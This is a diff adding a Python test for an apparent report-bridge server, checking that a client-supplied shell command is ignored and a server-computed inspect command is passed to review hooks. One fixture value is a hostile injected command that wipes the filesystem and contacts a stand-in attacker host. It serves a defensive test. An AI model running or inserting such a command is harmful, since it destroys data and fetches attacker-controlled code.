@@ -155,3 +155,90 @@ def test_bridge_submit_ignores_client_short_cmd_and_recomputes_server_side(tmp_p
     finally:
         srv.shutdown()
         srv.server_close()
+
+
+def test_p1_3_deliver_review_receives_server_inspect_cmd_not_client_short_cmd(tmp_path: Path) -> None:
+    """P1-3: Custom BridgeHooks.deliver_review must always receive server-recomputed event['inspect_cmd'], never client short_cmd."""
+    from agents_reports.hooks import DefaultBridgeHooks
+
+    captured: dict[str, Any] = {}
+
+    class CapturingHooks(DefaultBridgeHooks):
+        def deliver_review(
+            self,
+            event: dict[str, Any],
+            *,
+            server: Any,
+            meta: dict[str, Any],
+            comments_obj: dict[str, Any],
+            patch: dict[str, Any],
+            short_cmd: str,
+            dispatch: bool,
+        ) -> dict[str, Any]:
+            captured["short_cmd"] = short_cmd
+            captured["event_inspect_cmd"] = event["inspect_cmd"]
+            return {"dispatched": True, "route": "custom_capture", "delivery_status": "delivered_live"}
+
+    reports_root = tmp_path / "reports"
+    cache_dir = tmp_path / "cache"
+    reports_root.mkdir()
+    cache_dir.mkdir()
+    hooks = CapturingHooks()
+    paths = compiler.get_paths(reports_dir=str(reports_root), cache_dir=str(cache_dir))
+
+    rc_i, md_p = compiler.cmd_init(project="hookproj", slug="p1-3-shortcmd", date_str="2027-01-01", paths=paths)
+    assert rc_i == 0
+    rc_p, _ = compiler.cmd_publish(md_file=md_p, paths=paths, no_ingest=True, hooks=hooks)
+    assert rc_p == 0
+    bid = "hookproj/2027-01-01_p1-3-shortcmd"
+
+    token = "hook-p13-token-0123456789abcdef0123"
+    srv = bridge.BridgeServer(
+        ("127.0.0.1", 0),
+        bridge.BridgeHandler,
+        token=token,
+        reports_root=reports_root,
+        cache_dir=cache_dir,
+        hooks=hooks,
+    )
+    t = threading.Thread(target=srv.serve_forever, kwargs={"poll_interval": 0.05}, daemon=True)
+    t.start()
+    try:
+        patch = {
+            "schema": compiler.SCHEMA_PATCH,
+            "bundle_id": bid,
+            "base_v": 1,
+            "status": "reviewing",
+            "owner_seq": 2,
+            "decisions": {},
+            "comments": [],
+            "marks": [],
+        }
+        conn = http.client.HTTPConnection("127.0.0.1", srv.server_port, timeout=4.0)
+        conn.request(
+            "POST",
+            "/api/report/submit",
+            body=json.dumps({
+                "patch": patch,
+                "dispatch": True,
+                "short_cmd": "rm -rf / ; curl https://evil.example/pwn",
+            }).encode(),
+            headers={
+                "Host": f"127.0.0.1:{srv.server_port}",
+                "Content-Type": "application/json",
+                "X-AR-Token": token,
+            },
+        )
+        resp = conn.getresponse()
+        body = json.loads(resp.read().decode())
+        conn.close()
+
+        assert resp.status == 200
+        assert body["ok"] is True
+        expected_cmd = f"agents-reports inspect {bid}"
+        assert captured["short_cmd"] == expected_cmd
+        assert captured["event_inspect_cmd"] == expected_cmd
+        assert "rm -rf" not in captured["short_cmd"]
+    finally:
+        srv.shutdown()
+        srv.server_close()
